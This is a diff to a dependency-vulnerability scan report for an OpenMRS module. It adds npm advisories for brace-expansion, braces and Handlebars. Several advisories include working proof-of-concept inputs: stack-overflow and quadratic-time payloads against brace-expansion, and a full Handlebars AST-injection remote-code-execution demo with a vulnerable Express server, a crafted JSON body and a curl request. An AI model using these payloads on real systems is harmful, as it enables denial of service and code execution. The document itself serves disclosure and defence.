@@ -5,19 +5,19 @@
         "dataSource": [
 {
                 "name": "NVD API Last Checked",
-                "timestamp": "2026-09-11T15:08:03Z"
+                "timestamp": "2026-10-08T17:56:47Z"
             }
 ,{
                 "name": "NVD API Last Modified",
-                "timestamp": "2026-09-11T14:46:12Z"
+                "timestamp": "2026-10-08T17:46:19Z"
             }
 ,{
                 "name": "NVD Cache Last Checked",
-                "timestamp": "2026-09-11T15:08:03Z"
+                "timestamp": "2026-10-08T17:56:47Z"
             }
 ,{
                 "name": "NVD Cache Last Modified",
-                "timestamp": "2026-09-11T14:46:12Z"
+                "timestamp": "2026-10-08T17:46:19Z"
             }
         ]
 
@@ -25,7 +25,7 @@
     },
     "projectInfo": {
         "name": "openmrs-module-idgen",
-        "reportDate": "2026-09-11T22:04:53.967207829Z",
+        "reportDate": "2026-10-08T22:39:46.866462155Z",
         "credits": {
             "NVD": "This product uses the NVD API but is not endorsed or certified by the NVD. This report contains data retrieved from the National Vulnerability Database: https://nvd.nist.gov",
             "CISA": "This report may contain data retrieved from the CISA Known Exploited Vulnerability Catalog: https://www.cisa.gov/known-exploited-vulnerabilities-catalog",
@@ -1680,6 +1680,48 @@
             ,"vulnerabilities": [
  {
                 "source": "NPM",
+                "name": "GHSA-6j4f-fj2g-mc7p",
+"unscored": "true", "severity" : "high",
+                    "cvssv3": {
+                        "baseScore": 7.5
+                        ,"attackVector": "NETWORK"
+                        ,"attackComplexity": "LOW"
+                        ,"privilegesRequired": "NONE"
+                        ,"userInteraction": "NONE"
+                        ,"scope": "UNCHANGED"
+                        ,"confidentialityImpact": "NONE"
+                        ,"integrityImpact": "NONE"
+                        ,"availabilityImpact": "HIGH"
+                        ,"baseSeverity": "HIGH"
+,"version": "3.1"                    },
+                    "cwes": [
+                        "CWE-400",                        "CWE-674"                    ],
+                "description": "### Summary\n\n`parseCommaParts()` can exhaust the native stack and crash the process. There are two distinct ways to trigger it, both reachable from a single untrusted pattern string.\n\nThis is the parsing-side counterpart to CVE-2026-14257 \/ GHSA-mh99-v99m-4gvg. That fix made `expand_()` iterative and documented a constant-stack-depth guarantee, but `parseCommaParts()` was left recursive, so the guarantee only held for one of the two parsing paths.\n\n### Vector 1 - unbounded recursion on `post`\n\n`parseCommaParts()` recursed on the remainder of the string once per brace group:\n\n```js\nconst postParts = parseCommaParts(post)   \/\/ unbounded\n```\n\nA brace group containing many comma-separated groups drives one recursion level per group:\n\n```js\nexpand('{' + '{a},'.repeat(7000) + 'b}')\n\/\/ RangeError: Maximum call stack size exceeded\n```\n\nAbout 7,300 repetitions - roughly 29 KB of input - is enough on Node 24; roughly 6,300 (25 KB) on Node 18. The threshold is identical on every affected release line.\n\n### Vector 2 - `push.apply` with an unbounded array\n\nEven with the recursion removed, `parseCommaParts()` spread whole arrays into an argument list:\n\n```js\np.push.apply(p, postParts)\nparts.push.apply(parts, p)\n```\n\n`Function.prototype.apply` places one argument per element on the stack, so a single large array overflows it. This needs **no recursion depth at all** - the following reaches a recursion depth of exactly 1:\n\n```js\nexpand('{{x},' + 'a,'.repeat(125000) + 'b}')\n\/\/ RangeError: Maximum call stack size exceeded\n```\n\nThreshold is about 124,300 repetitions (~249 KB). This vector was not part of the original report; it was found while verifying the fix. A patch that only de-recurses but keeps `push.apply` leaves a working denial of service behind.\n\n### Why `max` and `maxLength` do not help\n\nBoth crashes happen during **parsing**, before any expansion. The payloads produce one result per group, so output size grows linearly with input and is never the limiter. `expand(payload, { max: 1, maxLength: 1 })` still overflows.\n\n### Impact\n\nAny application that passes an untrusted string to `expand()` - directly, or through `minimatch` \/ `glob` where it is a user-supplied glob pattern - can be crashed. In Node, a `RangeError` that the application does not catch terminates the process, so a server that globs user input is exposed to remote unauthenticated denial of service.\n\n`minimatch`'s own `MAX_PATTERN_LENGTH` cap (65,536) does not help against vector 1: the overflow threshold sits well below it. Confirmed on minimatch 10.2.6 - a 64,003-byte pattern passes the length check and overflows both `minimatch.braceExpand()` and `new minimatch.Minimatch()`.\n\nThis is an availability-only issue. No code execution and no data exposure.\n\n### Not a regression\n\n5.0.8 and 5.0.9 overflow at the same repetition count, so the gap predates the recent advisories; those fixes simply did not reach it. Verified affected on 1.1.18, 2.1.4, 3.0.6, 5.0.8 and 5.0.9, all at an identical threshold.\n\n### Patch\n\n`parseCommaParts()` is rewritten as a loop that carries the partial part across chunks, and every array append uses an element-by-element loop rather than `push.apply`. The redundant `if (!str) return ['']` guard is dropped - the loop returns `['']` for the empty string on its own.\n\nEquivalence of the old and new implementations was checked by differential testing: exhaustive over every string of `{`, `}`, `,`, `a` up to length 7 plus 300,000 random inputs - 322,000 cases, zero mismatches.\n\n### Severity note\n\nScored 7.5 High under CVSS 3.1 for consistency with the other availability advisories on this package (GHSA-mh99-v99m-4gvg, GHSA-rgw5-rvv9-x895), which use the same vector. The reporter self-assessed 6.9 Medium under CVSS 4.0 (`CVSS:4.0\/AV:N\/AC:L\/AT:N\/PR:N\/UI:N\/VC:N\/VI:N\/VA:L\/SC:N\/SI:N\/SA:N`).\n\n### Credit\n\nReported by baeseungwon1010, with a working proof of concept and a proposed patch. Vector 2 was identified during maintainer verification.",
+                "notes": "",
+                "references": [
+ {
+                        "source": "NPM Advisory reference: "
+,"url": "https:\/\/github.com\/advisories\/GHSA-6j4f-fj2g-mc7p","name": "https:\/\/github.com\/advisories\/GHSA-6j4f-fj2g-mc7p"                    }, {
+                        "source": "NPM Advisory reference: "
+,"url": "https:\/\/github.com\/juliangruber\/brace-expansion\/commit\/6735c94873ca570bcdd6a0690033bdd3126379d3","name": "https:\/\/github.com\/juliangruber\/brace-expansion\/commit\/6735c94873ca570bcdd6a0690033bdd3126379d3"                    }, {
+                        "source": "NPM Advisory reference: "
+,"url": "https:\/\/github.com\/juliangruber\/brace-expansion\/commit\/0bcbfc0a5928c3073d48f42999d1ce4fc1c42fbc","name": "https:\/\/github.com\/juliangruber\/brace-expansion\/commit\/0bcbfc0a5928c3073d48f42999d1ce4fc1c42fbc"                    }, {
+                        "source": "NPM Advisory reference: "
+,"url": "https:\/\/github.com\/juliangruber\/brace-expansion\/commit\/316359e6019c39b3254c8ba8e25dc586a480652c","name": "https:\/\/github.com\/juliangruber\/brace-expansion\/commit\/316359e6019c39b3254c8ba8e25dc586a480652c"                    }, {
+                        "source": "NPM Advisory reference: "
+,"url": "https:\/\/github.com\/juliangruber\/brace-expansion\/commit\/5171e681c0922b7ae8bfaf9a331e309107be6edc","name": "https:\/\/github.com\/juliangruber\/brace-expansion\/commit\/5171e681c0922b7ae8bfaf9a331e309107be6edc"                    }, {
+                        "source": "NPM Advisory reference: "
+,"url": "https:\/\/github.com\/juliangruber\/brace-expansion\/security\/advisories\/GHSA-6j4f-fj2g-mc7p","name": "https:\/\/github.com\/juliangruber\/brace-expansion\/security\/advisories\/GHSA-6j4f-fj2g-mc7p"                    }, {
+                        "source": "NPM Advisory reference: "
+,"url": "https:\/\/nvd.nist.gov\/vuln\/detail\/CVE-2026-102276","name": "https:\/\/nvd.nist.gov\/vuln\/detail\/CVE-2026-102276"                    }                ],
+                "vulnerableSoftware": [
+ {
+                        "software": { 
+                            "id":"cpe:2.3:a:*:brace-expansion:\\<1.1.19:*:*:*:*:*:*:*"
+                        }
+                    }                ]
+                }, {
+                "source": "NPM",
                 "name": "GHSA-mh99-v99m-4gvg",
 "unscored": "true", "severity" : "high",
                     "cvssv3": {
@@ -1728,6 +1770,46 @@
  {
                         "software": { 
                             "id":"cpe:2.3:a:*:brace-expansion:\\<1.1.17:*:*:*:*:*:*:*"
+                        }
+                    }                ]
+                }, {
+                "source": "NPM",
+                "name": "GHSA-qhr7-859c-m2p7",
+"unscored": "true", "severity" : "high",
+                    "cvssv3": {
+                        "baseScore": 7.5
+                        ,"attackVector": "NETWORK"
+                        ,"attackComplexity": "LOW"
+                        ,"privilegesRequired": "NONE"
+                        ,"userInteraction": "NONE"
+                        ,"scope": "UNCHANGED"
+                        ,"confidentialityImpact": "NONE"
+                        ,"integrityImpact": "NONE"
+                        ,"availabilityImpact": "HIGH"
+                        ,"baseSeverity": "HIGH"
+,"version": "3.1"                    },
+                    "cwes": [
+                        "CWE-400",                        "CWE-674"                    ],
+                "description": "### Summary\n\n`expand_()` recurses once per level of brace *nesting*. Deeply nested input exhausts the native stack and crashes the process.\n\nThis is distinct from CVE-2026-14257 \/ GHSA-mh99-v99m-4gvg, which made the *tail* iterative (recursion on `m.post`, driven by how many groups are chained). Nesting depth drives a different recursion that the tail fix never touched, so the documented constant-stack-depth guarantee only ever covered chained input, not nested input.\n\nIt is also distinct from GHSA-6j4f-fj2g-mc7p, which fixed recursion in `parseCommaParts()`. Both payloads below still crash with that fix applied.\n\n### Two recursion sites\n\n**Comma members.** Each alternative of a brace set is expanded by a recursive call, so nesting a set inside every alternative recurses once per level:\n\n```js\nexpand('{a,'.repeat(4000) + 'z' + '}'.repeat(4000))\n\/\/ RangeError: Maximum call stack size exceeded\n```\n\nCrashes at depth 3,907 - about **15.6 KB** of input.\n\n**Single set.** A brace set whose body parses to a single part is expanded by a recursive call before being re-wrapped (`x{{a,b}}y` -> `x{a}y x{b}y`), which recurses once per nesting level:\n\n```js\nexpand('{'.repeat(3200) + 'a,b' + '}'.repeat(3200))\n\/\/ RangeError: Maximum call stack size exceeded\n```\n\nCrashes at depth 3,125 - about **6.25 KB** of input. This is the cheapest stack-exhaustion payload known against this package: roughly a quarter the input of GHSA-6j4f-fj2g-mc7p (29 KB), and about a tenth of minimatch's `MAX_PATTERN_LENGTH` (65,536).\n\n### Why `max` and `maxLength` do not help\n\nBoth crashes happen while recursing into sub-expansions, before the result set grows. The payloads produce almost no output - the single-set case yields 2 results - so neither bound is ever the limiter. `expand(payload, { max: 1, maxLength: 1 })` still overflows.\n\n### Impact\n\nAny application passing an untrusted string to `expand()`, directly or through `minimatch` \/ `glob` as a user-supplied glob pattern, can be crashed. In Node a `RangeError` the application does not catch terminates the process, so a server globbing user input is exposed to remote unauthenticated denial of service.\n\nAvailability only. No code execution, no data exposure.\n\n### Affected versions\n\nVerified affected on 1.1.18, 2.1.4, 3.0.6 and 5.0.9, at near-identical depths on every line (single set: 3,125 on all four; comma members: 3,907-4,102). Not a regression from any recent fix - the gap predates them.\n\n### Patch\n\nA `maxDepth` bound (default `EXPANSION_MAX_DEPTH`) is threaded through `expand_()`. Past the cap a group is treated as non-expanding and returned literally, which is how the parser already handles a group that cannot expand. This matches the existing `max` \/ `maxLength` caps, which truncate rather than throw, so `expand()` continues never to throw on any input.\n\nThe default sits far above any realistic nesting depth and well below the crash threshold.",
+                "notes": "",
+                "references": [
+ {
+                        "source": "NPM Advisory reference: "
+,"url": "https:\/\/github.com\/advisories\/GHSA-qhr7-859c-m2p7","name": "https:\/\/github.com\/advisories\/GHSA-qhr7-859c-m2p7"                    }, {
+                        "source": "NPM Advisory reference: "
+,"url": "https:\/\/github.com\/juliangruber\/brace-expansion\/security\/advisories\/GHSA-qhr7-859c-m2p7","name": "https:\/\/github.com\/juliangruber\/brace-expansion\/security\/advisories\/GHSA-qhr7-859c-m2p7"                    }, {
+                        "source": "NPM Advisory reference: "
+,"url": "https:\/\/nvd.nist.gov\/vuln\/detail\/CVE-2026-102278","name": "https:\/\/nvd.nist.gov\/vuln\/detail\/CVE-2026-102278"                    }, {
+                        "source": "NPM Advisory reference: "
+,"url": "https:\/\/github.com\/juliangruber\/brace-expansion\/commit\/1efee7c397c191da6287a78ec19512476a966a7b","name": "https:\/\/github.com\/juliangruber\/brace-expansion\/commit\/1efee7c397c191da6287a78ec19512476a966a7b"                    }, {
+                        "source": "NPM Advisory reference: "
+,"url": "https:\/\/github.com\/juliangruber\/brace-expansion\/commit\/935d78f32f335b2ff76578e5c5e877d31ae9888c","name": "https:\/\/github.com\/juliangruber\/brace-expansion\/commit\/935d78f32f335b2ff76578e5c5e877d31ae9888c"                    }, {
+                        "source": "NPM Advisory reference: "
+,"url": "https:\/\/github.com\/juliangruber\/brace-expansion\/commit\/de84f144e9816f30e25fc8179e2e1249ab6df0db","name": "https:\/\/github.com\/juliangruber\/brace-expansion\/commit\/de84f144e9816f30e25fc8179e2e1249ab6df0db"                    }                ],
+                "vulnerableSoftware": [
+ {
+                        "software": { 
+                            "id":"cpe:2.3:a:*:brace-expansion:\\<1.1.20:*:*:*:*:*:*:*"
                         }
                     }                ]
                 }, {
@@ -1878,6 +1960,48 @@
                     }                ]
                 }, {
                 "source": "NPM",
+                "name": "GHSA-q2hr-2g5m-vwhr",
+"unscored": "true", "severity" : "moderate",
+                    "cvssv3": {
+                        "baseScore": 5.300000190734863
+                        ,"attackVector": "NETWORK"
+                        ,"attackComplexity": "LOW"
+                        ,"privilegesRequired": "NONE"
+                        ,"userInteraction": "NONE"
+                        ,"scope": "UNCHANGED"
+                        ,"confidentialityImpact": "NONE"
+                        ,"integrityImpact": "NONE"
+                        ,"availabilityImpact": "LOW"
+                        ,"baseSeverity": "MEDIUM"
+,"version": "3.1"                    },
+                    "cwes": [
+                        "CWE-400",                        "CWE-407"                    ],
+                "description": "### Summary\n\nExpanding `{a},b}`-shaped input takes time quadratic in the number of literal `}` characters, blocking the event loop.\n\nBash preserves a quirk where a brace group followed by a comma set still expands (`{a},b}`). The parser implements this by rewriting the string and restarting the scan. Each pass absorbs exactly one `}` and re-scans from the beginning, so `n` trailing braces cost `n` full passes.\n\n### Reproduction\n\n```js\nconst build = n => '{a}' + '}'.repeat(n) + ',z}'\n\nfor (const n of [8000, 16000, 32000, 64000, 128000]) {\n  const t = Date.now()\n  expand(build(n))\n  console.log(n, Date.now() - t + 'ms')\n}\n```\n\n| n | input | time | results |\n|---|---|---|---|\n| 8,000 | 8 KB | 110 ms | 2 |\n| 16,000 | 16 KB | 446 ms | 2 |\n| 32,000 | 32 KB | 1.7 s | 2 |\n| 64,000 | 64 KB | 6.9 s | 2 |\n| 128,000 | 128 KB | **27.7 s** | 2 |\n\n`ms\/n^2` is flat at ~1.7 and each doubling of `n` costs exactly 4.0x - quadratic. 128 KB of input blocks the event loop for nearly half a minute to produce two results.\n\n### Mechanism\n\nInstrumenting the rewrite branch confirms it runs exactly `n + 1` times, once per literal `}`, each re-scanning the whole string.\n\nThere is a second multiplier. The rewrite replaces the group's closing `}` with the internal `escClose` sentinel, which is `'\\0CLOSE' + Math.random() + '\\0'` - about 25 characters. The working string therefore *grows* by ~25 characters on every pass:\n\n| n | input length | final string length |\n|---|---|---|\n| 1,000 | 1,006 | 26,006 |\n| 8,000 | 8,006 | 208,006 |\n\nSo the input is inflated roughly 26x, and that factor multiplies both the quadratic constant and peak memory. This makes it partly a memory-pressure issue as well as a CPU one.\n\n### Why `max` and `maxLength` do not help\n\nThe cost is in parsing, before the result set exists. The payload yields 2 results regardless of size, so neither bound is ever reached.\n\n### Impact\n\nAn application passing an untrusted pattern to `expand()`, directly or through `minimatch` \/ `glob`, can have its event loop blocked for tens of seconds by a payload well under minimatch's 65,536-character cap. For a single-threaded Node server that is a full stall, not just a slow request.\n\nDegraded availability rather than a crash - the process recovers once the expansion completes.\n\n### Affected versions\n\nVerified affected on 1.1.18, 2.1.4, 3.0.6 and 5.0.9, all within a few percent of each other (~460-490 ms at n=16,000).\n\n### Patch\n\nThe rewrite loop gets an iteration bound. Past the cap the remaining string is treated as non-expanding and returned literally, consistent with the existing `max` \/ `maxLength` caps, which truncate rather than throw.\n\nNote this bounds the number of passes, not the cost of each: worst-case work remains proportional to `cap x input length`. The cap is set low enough that the residual is bounded in practice, and far above what any realistic `{a},b}` input needs.\n\n### Severity note\n\nScored 5.3 Medium (`A:L`) for consistency with GHSA-3jxr-9vmj-r5cp, the other algorithmic-complexity advisory on this package (CWE-407), which uses the same vector. The stack-exhaustion advisories on this package score `A:H` because they crash the process outright; this one stalls it.",
+                "notes": "",
+                "references": [
+ {
+                        "source": "NPM Advisory reference: "
+,"url": "https:\/\/nvd.nist.gov\/vuln\/detail\/CVE-2026-102277","name": "https:\/\/nvd.nist.gov\/vuln\/detail\/CVE-2026-102277"                    }, {
+                        "source": "NPM Advisory reference: "
+,"url": "https:\/\/github.com\/juliangruber\/brace-expansion\/commit\/33a5ef17b8d800bbfa8c52b14c39043b6aac1a96","name": "https:\/\/github.com\/juliangruber\/brace-expansion\/commit\/33a5ef17b8d800bbfa8c52b14c39043b6aac1a96"                    }, {
+                        "source": "NPM Advisory reference: "
+,"url": "https:\/\/github.com\/advisories\/GHSA-q2hr-2g5m-vwhr","name": "https:\/\/github.com\/advisories\/GHSA-q2hr-2g5m-vwhr"                    }, {
+                        "source": "NPM Advisory reference: "
+,"url": "https:\/\/github.com\/juliangruber\/brace-expansion\/commit\/ffdfa3e3806bed17c0874b8f1439b084de354a7e","name": "https:\/\/github.com\/juliangruber\/brace-expansion\/commit\/ffdfa3e3806bed17c0874b8f1439b084de354a7e"                    }, {
+                        "source": "NPM Advisory reference: "
+,"url": "https:\/\/github.com\/juliangruber\/brace-expansion\/security\/advisories\/GHSA-q2hr-2g5m-vwhr","name": "https:\/\/github.com\/juliangruber\/brace-expansion\/security\/advisories\/GHSA-q2hr-2g5m-vwhr"                    }, {
+                        "source": "NPM Advisory reference: "
+,"url": "https:\/\/github.com\/juliangruber\/brace-expansion\/commit\/bdff773f98e5988616b7039cc9b508df5d640b22","name": "https:\/\/github.com\/juliangruber\/brace-expansion\/commit\/bdff773f98e5988616b7039cc9b508df5d640b22"                    }, {
+                        "source": "NPM Advisory reference: "
+,"url": "https:\/\/github.com\/juliangruber\/brace-expansion\/commit\/c55e67d8d8b1c56a2474afff15c2891166b2d364","name": "https:\/\/github.com\/juliangruber\/brace-expansion\/commit\/c55e67d8d8b1c56a2474afff15c2891166b2d364"                    }                ],
+                "vulnerableSoftware": [
+ {
+                        "software": { 
+                            "id":"cpe:2.3:a:*:brace-expansion:\\<1.1.21:*:*:*:*:*:*:*"
+                        }
+                    }                ]
+                }, {
+                "source": "NPM",
                 "name": "GHSA-v6h2-p8h4-qcjw",
 "unscored": "true", "severity" : "low",
                     "cvssv3": {
@@ -2010,6 +2134,48 @@
  {
                         "software": { 
                             "id":"cpe:2.3:a:*:braces:\\<3.0.3:*:*:*:*:*:*:*"
+                        }
+                    }                ]
+                }, {
+                "source": "NPM",
+                "name": "GHSA-vfj7-8cjw-p6xm",
+"unscored": "true", "severity" : "high",
+                    "cvssv3": {
+                        "baseScore": 7.5
+                        ,"attackVector": "NETWORK"
+                        ,"attackComplexity": "LOW"
+                        ,"privilegesRequired": "NONE"
+                        ,"userInteraction": "NONE"
+                        ,"scope": "UNCHANGED"
+                        ,"confidentialityImpact": "NONE"
+                        ,"integrityImpact": "NONE"
+                        ,"availabilityImpact": "HIGH"
+                        ,"baseSeverity": "HIGH"
+,"version": "3.1"                    },
+                    "cwes": [
+                        "CWE-674"                    ],
+                "description": "braces through 3.0.3 contains a stack overflow vulnerability in the recursive AST walkers that lack depth guards. Attackers can supply deeply nested brace patterns under the character limit to exhaust the call stack and terminate the Node.js process with an uncaught RangeError.",
+                "notes": "",
+                "references": [
+ {
+                        "source": "NPM Advisory reference: "
+,"url": "https:\/\/nvd.nist.gov\/vuln\/detail\/CVE-2026-93687","name": "https:\/\/nvd.nist.gov\/vuln\/detail\/CVE-2026-93687"                    }, {
+                        "source": "NPM Advisory reference: "
+,"url": "https:\/\/github.com\/advisories\/GHSA-vfj7-8cjw-p6xm","name": "https:\/\/github.com\/advisories\/GHSA-vfj7-8cjw-p6xm"                    }, {
+                        "source": "NPM Advisory reference: "
+,"url": "https:\/\/github.com\/micromatch\/braces\/blob\/3.0.3\/lib\/expand.js#L102-L105","name": "https:\/\/github.com\/micromatch\/braces\/blob\/3.0.3\/lib\/expand.js#L102-L105"                    }, {
+                        "source": "NPM Advisory reference: "
+,"url": "https:\/\/github.com\/micromatch\/braces\/issues\/70","name": "https:\/\/github.com\/micromatch\/braces\/issues\/70"                    }, {
+                        "source": "NPM Advisory reference: "
+,"url": "https:\/\/github.com\/micromatch\/braces\/blob\/3.0.3\/lib\/parse.js#L38-L40","name": "https:\/\/github.com\/micromatch\/braces\/blob\/3.0.3\/lib\/parse.js#L38-L40"                    }, {
+                        "source": "NPM Advisory reference: "
+,"url": "https:\/\/github.com\/micromatch\/braces\/blob\/3.0.3\/lib\/compile.js#L49-L53","name": "https:\/\/github.com\/micromatch\/braces\/blob\/3.0.3\/lib\/compile.js#L49-L53"                    }, {
+                        "source": "NPM Advisory reference: "
+,"url": "https:\/\/www.vulncheck.com\/advisories\/braces-through-3.0.3-stack-overflow-via-deeply-nested-patterns","name": "https:\/\/www.vulncheck.com\/advisories\/braces-through-3.0.3-stack-overflow-via-deeply-nested-patterns"                    }                ],
+                "vulnerableSoftware": [
+ {
+                        "software": { 
+                            "id":"cpe:2.3:a:*:braces:\\<\\=3.0.3:*:*:*:*:*:*:*"
                         }
                     }                ]
                 }            ]        },{
@@ -4913,6 +5079,46 @@
                     }                ]
                 }, {
                 "source": "NPM",
+                "name": "GHSA-8r5x-fm3f-whwj",
+"unscored": "true", "severity" : "critical",
+                    "cvssv3": {
+                        "baseScore": 9.800000190734863
+                        ,"attackVector": "NETWORK"
+                        ,"attackComplexity": "LOW"
+                        ,"privilegesRequired": "NONE"
+                        ,"userInteraction": "NONE"
+                        ,"scope": "UNCHANGED"
+                        ,"confidentialityImpact": "HIGH"
+                        ,"integrityImpact": "HIGH"
+                        ,"availabilityImpact": "HIGH"
+                        ,"baseSeverity": "CRITICAL"
+,"version": "3.1"                    },
+                    "cwes": [
+                        "CWE-843",                        "CWE-94"                    ],
+                "description": "## Summary\n\n`Handlebars.compile()` and `Handlebars.precompile()` accept a pre-parsed AST as well as a template string. Handlebars 4.7.9 added validation for such ASTs. It only checks values on `PathExpression`, `NumberLiteral` and `BooleanLiteral` nodes, and the compiler still writes several other AST values into the generated JavaScript unchecked.\n\nIf an application passes an untrusted object to `compile()` or `precompile()`, such as a parsed JSON request body, that object can carry arbitrary JavaScript. With `compile()`, the code runs on the server when the template renders. With `precompile()`, it ends up in the precompiled output and runs wherever that output is loaded.\n\nApplications that only ever pass template **strings** are not affected.\n\nThis bypasses the AST validation added in 4.7.9 for GHSA-2w6w-674q-4c4q, GHSA-xhpv-hc6g-r9c6 and GHSA-3mfm-83xf-c92r.\n\n## Details\n\nThe 4.7.9 validator runs in `parseWithoutProcessing()` and walks the whole AST. It only checks values on nodes whose `type` is `PathExpression`, `NumberLiteral` or `BooleanLiteral`. It passes over plain objects without a `type`, and over strings and other non-object values. The compiler reads these values from other places and writes them into the generated code as-is:\n\n| AST value | Written into generated code as | Compile options needed |\n| --- | --- | --- |\n| `Program.blockParams.length` | `container.program(<index>, data, <length>)` | none (default options) |\n| `depth` on a param that is not a `PathExpression`, e.g. a `StringLiteral` | `depths[<depth>]` | `stringParams: true` |\n| A `StringLiteral.value` that is not a string | raw JavaScript literal | `stringParams: true` |\n| A `PathExpression.original` that is not a string | raw JavaScript literal | `stringParams: true` |\n\nThe first row works with default options. A `Program` with `blockParams: { \"length\": \"<JS expression>\" }` passes validation because:\n\n1. the `blockParams` object has no `type`, so none of the type-specific checks apply, and\n2. the walker skips the string under `length` because it is not an object.\n\nThe compiler then reads `program.blockParams.length` and writes the string directly into the template function. The `container.program(...)` call is part of the helper options object, which is built before the helper is looked up. The code therefore runs on render even if the block's helper does not exist.\n\n## Proof of Concept\n\n1. Start a server that compiles request input:\n\n```js\nimport express from \"express\";\nimport Handlebars from \"handlebars\";\n\nconst app = express();\napp.use(express.json());\n\napp.post(\"\/api\/render\", (req, res) => {\n  const template = Handlebars.compile(req.body.text); \/\/ `text` may be an object, not a string\n  res.send(template());\n});\n\napp.listen(2123);\n```\n\n2. Save this request body as `poc.json`. `missingHelper` does not need to exist:\n\n```json\n{\n  \"text\": {\n    \"type\": \"Program\",\n    \"loc\": { \"start\": { \"line\": 1, \"column\": 0 } },\n    \"body\": [\n      {\n        \"type\": \"BlockStatement\",\n        \"path\": {\n          \"type\": \"PathExpression\", \"data\": false, \"depth\": 0,\n          \"parts\": [\"missingHelper\"], \"original\": \"missingHelper\",\n          \"loc\": { \"start\": { \"line\": 1, \"column\": 0 } }\n        },\n        \"params\": [],\n        \"program\": {\n          \"type\": \"Program\",\n          \"blockParams\": {\n            \"length\": \"(()=>{throw new Error('Injected code ran as uid ' + process.getuid())})()\"\n          },\n          \"body\": [],\n          \"loc\": { \"start\": { \"line\": 1, \"column\": 0 } }\n        },\n        \"openStrip\": { \"open\": false, \"close\": false },\n        \"inverseStrip\": { \"open\": false, \"close\": false },\n        \"closeStrip\": { \"open\": false, \"close\": false },\n        \"loc\": { \"start\": { \"line\": 1, \"column\": 0 } }\n      }\n    ]\n  }\n}\n```\n\n3. Send the request:\n\n```sh\ncurl -s -X POST 'http:\/\/127.0.0.1:2123\/api\/render' \\\n     -H 'Content-Type: application\/json' --data-binary @poc.json\n```\n\nThe server responds with HTTP 500 and an error page showing the injected code ran inside the Node.js process:\n\n```\nError: Injected code ran as uid 1000\n```\n\n## Impact\n\nAn application is affected if untrusted input can reach `Handlebars.compile()` or `Handlebars.precompile()` as an object instead of a string. A common way this happens is passing a field from a JSON request body straight to `compile()`.\n\n- **`compile()`**: arbitrary JavaScript runs in the Node.js process with the application's privileges (remote code execution).\n- **`precompile()`**: the injected code is written into the precompiled template and runs wherever that template is loaded, for example in users' browsers.\n\n\n## Workarounds\n\n- **Validate input type** before calling `Handlebars.compile()`: ensure the argument is always a  `string`, never a plain object or JSON-deserialized value.\n  ```javascript\n  if (typeof templateInput !== 'string') {\n    throw new TypeError('Template must be a string');\n  }\n  ```\n- Use the Handlebars **runtime-only** build (`handlebars\/runtime`) on the server if templates are  pre-compiled at build time; `compile()` will be unavailable.\n\n## Credits\n\n### Variant `Program.blockParams`\n- [Nick Mykhailyshyn - @whoareme](https:\/\/x.com\/whoareme33)\n- [jmoritzc53 ](https:\/\/github.com\/jmoritzc53)\n- [bhaswanthc ](https:\/\/github.com\/bhaswanthc)\n- [dinhvaren ](https:\/\/github.com\/dinhvaren)\n- [n0tra4e ](https:\/\/github.com\/n0tra4e) \n- [PellaML](https:\/\/github.com\/PellaML)\n- [kustundag](https:\/\/github.com\/kustundag)\n- [kagebunsher](https:\/\/github.com\/kagebunsher)\n- [sanmatte](https:\/\/github.com\/sanmatte)\n\n### Variant `BooleanLiteral|NumberLiteral.value`\n\n- [sondt99 ](https:\/\/github.com\/sondt99) Thai Son Dinh from VinSOC Labs (R&D)\n- [Ahmed-Elmahgob ](https:\/\/github.com\/Ahmed-Elmahgob)\n- [nikolakojic-rasit ](https:\/\/github.com\/nikolakojic-rasit)\n- [vk-can](https:\/\/github.com\/vk-can)\n- [shenhuanageshei](https:\/\/github.com\/shenhuanageshei)\n- [kustundag](https:\/\/github.com\/kustundag)\n- [kagebunsher](https:\/\/github.com\/kagebunsher)\n- [ffasterss](https:\/\/github.com\/ffasterss)\n\n### Variant `PathExpression.depth`\n\n- [hibrian827](https:\/\/github.com\/hibrian827) Team Atlanta\n- [oss-security-shopify](https:\/\/github.com\/oss-security-shopify)",
+                "notes": "",
+                "references": [
+ {
+                        "source": "NPM Advisory reference: "
+,"url": "https:\/\/github.com\/handlebars-lang\/handlebars.js\/pull\/2185","name": "https:\/\/github.com\/handlebars-lang\/handlebars.js\/pull\/2185"                    }, {
+                        "source": "NPM Advisory reference: "
+,"url": "https:\/\/github.com\/handlebars-lang\/handlebars.js\/releases\/tag\/v4.7.10","name": "https:\/\/github.com\/handlebars-lang\/handlebars.js\/releases\/tag\/v4.7.10"                    }, {
+                        "source": "NPM Advisory reference: "
+,"url": "https:\/\/github.com\/advisories\/GHSA-8r5x-fm3f-whwj","name": "https:\/\/github.com\/advisories\/GHSA-8r5x-fm3f-whwj"                    }, {
+                        "source": "NPM Advisory reference: "
+,"url": "https:\/\/github.com\/handlebars-lang\/handlebars.js\/security\/advisories\/GHSA-8r5x-fm3f-whwj","name": "https:\/\/github.com\/handlebars-lang\/handlebars.js\/security\/advisories\/GHSA-8r5x-fm3f-whwj"                    }, {
+                        "source": "NPM Advisory reference: "
+,"url": "https:\/\/nvd.nist.gov\/vuln\/detail\/CVE-2026-106446","name": "https:\/\/nvd.nist.gov\/vuln\/detail\/CVE-2026-106446"                    }, {
+                        "source": "NPM Advisory reference: "
+,"url": "https:\/\/github.com\/handlebars-lang\/handlebars.js\/commit\/703fdcc5fd6cc8d1cc0c33cc19de40c467c4b8d2","name": "https:\/\/github.com\/handlebars-lang\/handlebars.js\/commit\/703fdcc5fd6cc8d1cc0c33cc19de40c467c4b8d2"                    }                ],
+                "vulnerableSoftware": [
+ {
+                        "software": { 
+                            "id":"cpe:2.3:a:*:handlebars:\\>\\=4.0.0\\<\\=4.7.9:*:*:*:*:*:*:*"
+                        }
+                    }                ]
+                }, {
+                "source": "NPM",
                 "name": "GHSA-f2jv-r9rf-7988",
 "unscored": "true", "severity" : "critical",
                     "cvssv3": {
@@ -5005,6 +5211,34 @@
  {
                         "software": { 
                             "id":"cpe:2.3:a:*:handlebars:\\>\\=4.0.0\\<4.3.0:*:*:*:*:*:*:*"
+                        }
+                    }                ]
+                }, {
+                "source": "NPM",
+                "name": "GHSA-p8wg-vrv2-v86f",
+"unscored": "true", "severity" : "critical",
+                    "cwes": [
+                        "CWE-1289",                        "CWE-184"                    ],
